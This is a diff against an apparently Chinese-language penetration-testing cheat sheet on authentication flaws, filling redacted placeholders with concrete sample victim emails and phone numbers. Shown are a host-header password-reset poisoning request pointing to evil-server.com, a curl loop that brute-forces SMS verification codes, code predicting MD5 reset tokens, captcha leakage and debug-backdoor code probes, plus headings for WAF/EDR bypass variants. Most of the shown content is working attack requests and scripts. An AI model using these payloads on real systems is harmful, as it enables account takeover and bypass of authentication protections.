@@ -276,7 +276,7 @@ Host: evil-server.com
 X-Forwarded-Host: evil-server.com
 Content-Type: application/json
 
-{"email": "<EMAIL-REDACTED>"}
+{"email": "victim@target.com"}
 
 # 受害者收到的重置链接变为：
 # https://evil-server.com/reset?token=abc123
@@ -289,7 +289,7 @@ _暴力破解4-6位验证码，测试是否有频率限制_
 for code in $(seq -w 0000 9999); do
   response=$(curl -s -X POST "https://{TARGET}/api/verify-code" \
     -H "Content-Type: application/json" \
-    -d "{\"phone\":\"<PHONE-REDACTED>\",\"code\":\"$code\"}")
+    -d "{\"phone\":\"13800138000\",\"code\":\"$code\"}")
   if echo "$response" | grep -q "success"; then
     echo "[+] Code found: $code"
     break
@@ -318,10 +318,10 @@ token2: 1707811260_user2
 
 # 可预测的token生成
 import hashlib
-token = <REDACTED>"{timestamp}_{email}".encode()).hexdigest()
+token = hashlib.md5(f"{timestamp}_{email}".encode()).hexdigest()
 
 # 使用已知信息构造重置token
-predicted = hashlib.md5(b"<EMAIL-REDACTED>").hexdigest()
+predicted = hashlib.md5(b"1707811200_victim@target.com").hexdigest()
 ```
 
 **WAF/EDR 绕过变体：**
@@ -361,7 +361,7 @@ POST /api/send-sms HTTP/1.1
 Host: {TARGET}
 Content-Type: application/json
 
-{"phone": "<PHONE-REDACTED>"}
+{"phone": "13800138000"}
 
 # 响应可能泄露
 {"code": 200, "captcha": "8462", "message": "发送成功"}
@@ -414,8 +414,8 @@ _测试开发者遗留的万能验证码或调试后门_
 123456
 
 # 测试接口调试后门
-{"phone": "<PHONE-REDACTED>", "code": "000000", "debug": true}
-{"phone": "<PHONE-REDACTED>", "code": "master_code"}
+{"phone": "13800138000", "code": "000000", "debug": true}
+{"phone": "13800138000", "code": "master_code"}
 ```
 
 **WAF/EDR 绕过变体：**
